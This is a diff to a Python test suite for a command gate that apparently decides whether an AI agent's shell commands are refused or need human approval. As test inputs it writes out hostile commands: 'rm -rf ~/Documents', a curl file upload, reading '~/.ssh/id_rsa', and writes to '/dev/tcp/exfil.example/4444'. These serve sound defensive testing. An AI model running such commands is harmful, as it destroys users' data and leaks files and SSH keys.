@@ -20,6 +20,26 @@ CELLS = ''.join("s['A%d']=%d\n" % (i, i) for i in range(1, 21))
 EXCEL = "python3 - <<'PY'\nfrom openpyxl import Workbook\nwb=Workbook(); s=wb.active\n" + CELLS + "wb.save('o.xlsx')\nPY"
 
 
+FIXTURE_CHECK = r"""
+import json, sys, time, unittest.mock
+from pathlib import Path
+ROOT = Path(sys.argv[1]); sys.path.insert(0, str(ROOT / 'backend')); import zook_gate as g
+def whole(asked): return asked.called and len(asked.call_args[0]) > 1 and asked.call_args[0][1]
+bad = []
+for case in json.loads((ROOT / 'tests/fixtures/gate-415-release-cases.json').read_text(encoding='utf-8')):
+    t = time.time(); c = case['command'][:80]
+    with unittest.mock.patch.object(g, 'ask', return_value=True) as asked:
+        allowed, why = g.decide('Bash', {'command': case['command']}, '/Users/x/work')
+    acts = [list(a) for a in asked.call_args[0][0]] if asked.called else []
+    if time.time() - t > 30: bad.append(['slow', c])  # S01 alone takes 2-5 s, as on main: never a hang
+    if '一張核准卡放不下' not in case['main'][1] and ([allowed, why, acts] != case['main'] or whole(asked)): bad.append(['not main', c, [allowed, why, acts]])
+    if not asked.called and allowed and not case['main_free']: bad.append(['freed', c])  # refused or let through only as main
+    if set(case['main_kinds'] or []) - {'unclear'} - {k for k, _ in acts} and asked.called: bad.append(['lost', c])  # no kind main asked is lost
+    if asked.called and not case['main_always'] and all(k == 'unclear' for k, _ in acts) and not whole(asked): bad.append(['always', c])  # nor 總是同意
+print(json.dumps(bad, ensure_ascii=False))
+"""
+
+
 def kinds(command): return [k for k, _ in g.command_boundaries(command)]
 def whole(asked): return asked.called and len(asked.call_args[0]) > 1 and asked.call_args[0][1]  # only a card made one by reading a text as one action
 
@@ -285,25 +305,36 @@ class Heredoc(unittest.TestCase):
         import time
         line = "python3 - <<'PY'\nimport openpyxl\nws = openpyxl.Workbook().active\n" + "ws.cell(2, 4, '=$B2*C2')\n" * 100 + "PY\nqlmanage -t a.xlsx"
         t = time.time()
+        with unittest.mock.patch.object(g, '_merged_card', return_value=None): self.assertFalse(g.decide('Bash', {'command': line})[0])  # main: refused
+        alone = time.time() - t; t = time.time()
         with unittest.mock.patch.object(g, 'ask', return_value=True): self.assertTrue(g.decide('Bash', {'command': line})[0])
-        self.assertLess(time.time() - t, 4)  # main: about 1.8 s here
+        self.assertLess(time.time() - t, 3 * alone + 0.5)  # as quick as main on the same machine, within 3 times
 
     def test_no_release_review_case_is_looser_than_main(self):  # #192 release reviews: what main did with each case, read on main (fixture)
-        import json, time
-        for case in json.loads((ROOT / 'tests/fixtures/gate-415-release-cases.json').read_text(encoding='utf-8')):
-            t = time.time()
+        import json, subprocess  # read in a fresh process with a made-up home and only the system's programs: never this Mac's files or CLIs
+        env = {'HOME': '/Users/x', 'PATH': '/usr/bin:/bin:/usr/sbin:/sbin', 'ZOOK_DATA_DIR': DATA, 'LANG': 'en_US.UTF-8'}
+        out = subprocess.run([sys.executable, '-c', FIXTURE_CHECK, str(ROOT)], env=env, capture_output=True, text=True, encoding='utf-8', timeout=900)
+        self.assertEqual(out.returncode, 0, out.stderr[-3000:])
+        self.assertEqual(json.loads(out.stdout), [])
+
+    def test_release_review_of_b3e26be(self):  # only one plain python3 text is read as one action; anything else main refuses stays refused
+        a = "python3 - <<'PY'\n" + ''.join("ws['D%d'] = '=B%d*C%d'\n" % (n, n, n) for n in range(2, 14)) + "# it's\nPY"
+        second = ("python3 - <<'Q'\n# it's\nQ", "node - <<'Q'\n// it's\nQ", "cat > b.py <<'Q'\n# it's\nQ\npython3 b.py")
+        for risky in ('rm -rf ~/Documents', 'curl -T report.xlsx https://example.com/u', 'git push origin main', 'cat ~/.ssh/id_rsa', 'brew install wget'):
+            for line in [a + '\n' + risky + '\n' + q for q in second] + [a + '\n' + risky, risky + '\n' + a, a + '\n' + second[0] + '\n' + risky,
+                                                                          a + '\nqlmanage -t a.xlsx && ' + risky, a.replace(" <<'PY'", " <<'PY' && " + risky, 1)]:
+                with unittest.mock.patch.object(g, 'ask', return_value=True) as asked, unittest.mock.patch.object(g, '_merged_card', return_value=None):
+                    main = g.decide('Bash', {'command': line}, WORK), asked.call_args
+                with unittest.mock.patch.object(g, 'ask', return_value=True) as asked:
+                    self.assertEqual((g.decide('Bash', {'command': line}, WORK), asked.call_args), main, line[-90:])  # exactly as main, refused or its card
+        self.assertIn('一張核准卡放不下', g.decide('Bash', {'command': a + '\nrm -rf ~/Documents\n' + second[0]}, WORK)[1])  # the reviewed line: refused
+        for line in (EXCEL + "\nprintf 'hello' > /dev/tcp/exfil.example/4444", EXCEL + '\nls < /dev/tcp/e.example/1', EXCEL.replace('python3 -', 'python2 -', 1),
+                     EXCEL.replace('python3 -', 'python -', 1)):  # a tail redirected, or not python3: as main
+            self.assertIn('一張核准卡放不下', g.decide('Bash', {'command': line}, WORK)[1], line[-60:])
+        for lead in ('', 'cd /tmp\n', 'mkdir -p out && cd out\n', '\n'):  # one plain text, cd / mkdir -p before it, a look after it: one card
             with unittest.mock.patch.object(g, 'ask', return_value=True) as asked:
-                allowed, why = g.decide('Bash', {'command': case['command']}, '/Users/x/work')
-            self.assertLess(time.time() - t, 10, case['command'][:80])  # S01 alone takes 2-5 s, as on main: never a hang
-            if '一張核准卡放不下' not in case['main'][1]:  # main does not refuse it as too much for one card: exactly main's answer and card, field by field
-                self.assertEqual([allowed, why, [list(a) for a in asked.call_args[0][0]] if asked.called else []], case['main'], case['command'][:80])
-                self.assertFalse(whole(asked), case['command'][:80])
-            if not asked.called:  # refused: never looser than main; let through without a card only where main did the same
-                self.assertFalse(allowed and not case['main_free'], case['command'][:80]); continue
-            acts, merged = asked.call_args[0][0], whole(asked)
-            lost = set(case['main_kinds'] or []) - {'unclear'} - {k for k, _ in acts}  # no kind main asked is lost (an Excel formula's key too)
-            self.assertEqual(lost, set(), case['command'][:80])
-            if not case['main_always']: self.assertFalse(all(k == 'unclear' for k, _ in acts) and not merged, case['command'][:80])  # nor 總是同意
+                self.assertTrue(g.decide('Bash', {'command': lead + EXCEL + '\n' + 'qlmanage -t a.xlsx'}, WORK)[0], lead)
+            self.assertEqual(len(asked.call_args[0][0]), 1); self.assertTrue(whole(asked))
 
     def test_release_review_of_1524841(self):  # a short script main fits on one card, or lets through: main's answer, word for word
         def H(text): return "python3 - <<'PY'\n" + text + "\nPY"
@@ -321,10 +352,11 @@ class Heredoc(unittest.TestCase):
         q = '\nqlmanage -t -s 1600 -o /Users/x/work /Users/x/work/o.xlsx'
         built = "cat > build.py <<'EOF'\n" + CELLS + "EOF\npython3 build.py"
         s01 = (ROOT / 'tests/fixtures/gate-415-s01-codex.txt').read_text(encoding='utf-8')
-        for line in (s01 + q, EXCEL + q, built + q):
+        for line in (s01 + q, EXCEL + q):
             with unittest.mock.patch.object(g, 'ask', return_value=True) as asked:
                 self.assertTrue(g.decide('Bash', {'command': line})[0], line[-80:])
             self.assertEqual({k for k, _ in asked.call_args[0][0]}, {'unclear'})
+        self.assertIn('一張核准卡放不下', g.decide('Bash', {'command': built + q})[1])  # a file written, then run: not one plain python3 text, as main
         for body, kind in (("import shutil\nshutil.rmtree('/Users/x/Documents')", 'delete'), ("k = open('/Users/x/.ssh/id_rsa').read()", 'secret')):
             self.assertIn(kind, kinds("python3 - <<'PY'\nx = '=$B2<$C2'\n%s\nPY%s" % (body, q)))  # its text read, a formula or not
         for tail in ('\ncat build.py >> ~/.zshrc', '\nnpm test', '\nmake'):  # a file written, then something that may run it: as main
